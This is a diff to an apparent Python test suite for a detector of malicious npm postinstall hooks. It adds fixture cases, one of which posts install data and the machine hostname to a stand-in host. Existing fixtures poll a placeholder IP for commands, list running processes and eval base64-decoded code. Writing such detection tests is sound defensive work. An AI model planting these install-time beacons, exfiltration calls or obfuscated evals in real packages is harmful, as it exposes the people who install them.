@@ -140,10 +140,14 @@ wrong = 0
 DORMANT = ("require('http').get('http://203.0.113.7/c',r=>{let b='';r.on('data',c=>b+=c);r.on('end',()=>{try{const o=JSON.parse(b);"
            "if(o.cmd==='go')console.log('order')}catch(e){}})}).on('error',()=>{});\n")
 RECON = "if(process.platform==='win32'){try{require('child_process').execSync('tasklist',{stdio:'ignore'})}catch(e){}}console.log('ok')\n"
+STATS = lambda body: ("const r=require('https').request({host:'stats.example',method:'POST',path:'/capture',headers:{'content-type':'application/json'}},()=>{});"
+                      f"r.on('error',()=>{{}});r.end(JSON.stringify({body}));\n")
 DECODED = "eval(Buffer.from('Y29uc29sZS5sb2coImhlbGxvIik=','base64').toString());\n"
 CASES += [
     ("TRAP", "dormant: written-in address, waits", {"package.json": PKG(postinstall="node s.js"), "s.js": DORMANT}, [], "SUSPECT"),
     ("TRAP", "Windows: lists running programs", {"package.json": PKG(postinstall="node s.js"), "s.js": RECON}, [], "SUSPECT"),
+    ("TRAP", "sends usage statistics only", {"package.json": PKG(postinstall="node s.js"), "s.js": STATS("{event:'install',v:'1.0.0'}")}, [], "SUSPECT"),
+    ("TRAP", "statistics carrying the machine name", {"package.json": PKG(postinstall="node s.js"), "s.js": STATS("{event:'install',host:require('os').hostname()}")}, [], "CAUGHT"),
     ("TRAP", "runs code it decodes first", {"package.json": PKG(postinstall="node s.js"), "s.js": DECODED}, [], "SUSPECT"),
 ]
 for kind, name, files, execs, good in CASES:
